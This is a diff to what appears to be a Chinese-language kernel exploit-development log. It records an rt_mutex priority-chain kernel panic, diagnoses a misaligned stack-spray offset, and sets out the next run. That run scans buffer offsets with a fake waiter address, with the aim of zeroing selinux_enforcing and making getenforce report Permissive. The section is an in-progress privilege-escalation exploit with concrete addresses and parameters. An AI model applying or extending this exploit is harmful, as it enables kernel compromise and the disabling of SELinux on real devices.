@@ -2769,3 +2769,34 @@ G12_STAMP_PS=1 + G12_PS_SELF=1（stamp_waiter 内）：
 2) 定型：G12_PS_SELF=1 + G12_W_RIGHT=0xffffff800a4e5200 + G12_W_OWNER=0
    ⇒ 期望 *(selinux_enforcing)=0 ⇒ getenforce=Permissive（判据 B）
 ```
+
+## A199 链入口已确证；[5] 处 `lock == NULL` ⇒ 喷涂载体整体偏移
+
+### KP1600 原始（G12_STAMP_PS=1 + G12_PS_MARK=1 + WALK_SCHED）
+```
+Unable to handle kernel NULL pointer dereference at address 0000000000000000
+pc : _raw_spin_trylock+0x1c/0xa0        lr : rt_mutex_adjust_prio_chain+0x2d4/0x858
+x0 : 0000000000000000                    x5 : ffffffc10b5e0f40
+Call trace: _raw_spin_trylock+0x1c → rt_mutex_adjust_prio_chain+0x2d4 → rt_mutex_adjust_pi+0xa0
+            → __sched_setscheduler+0x8f0 → __arm64_sys_sched_setattr+0x318
+Stack: 0xffffff8026963ca0 to 0xffffff8026964000   （这是 main，不是 W）
+KP 里 `dead0000` 只出现在无关 kworker 栈（2 次）
+```
+### 判读（三条硬事实）
+```
+① 链入口 100% 确认：sched_setattr(W) → rt_mutex_adjust_pi → adjust_prio_chain（不是 H_B）
+② [5] 的 lock = waiter->lock 读出来是 **0** ⇒ W 栈上那块 rt_waiter 内存已被清零
+③ 我们三种载体（sigreturn / pselect-PS / 默认 MCAST）写进去的毒值都没出现在该位置
+⇒ 载体落点与真实 waiter 位置相差约 0x1b0（我们按要 0x3cc8、真实 waiter 0x3b18）
+   ★但注意：0x3b18 是 A159 在**旧流程**测的；本轮流程（RQ2 成功出口 + W 继续 syscall）
+     里 rt_waiter 的深度需要**重新标定**
+```
+### 下一轮（明确、可执行）
+```
+用 G12_STAMP_PS + G12_PS_SELF + G12_W_RIGHT=0xffffff800a4e5200 + G12_W_OWNER=0
+对 G12_BUF_OFF 做**扫描**（0x3a80..0x3d40，步长 0x40），每次跑一把：
+   · 若落到 waiter 上 ⇒ [5] 不再是 NULL（会出现新的崩溃签名或直接 getenforce=Permissive）
+   · 若仍 NULL ⇒ 换下一档
+判定：`getenforce` 变 Permissive（判据 B）或 KP 的 x0 变成我们给的假锁地址
+（已备：G12_W_RIGHT / G12_W_OWNER / G12_BUF_OFF 三个开关都在 stamp_waiter 里现成）
+```
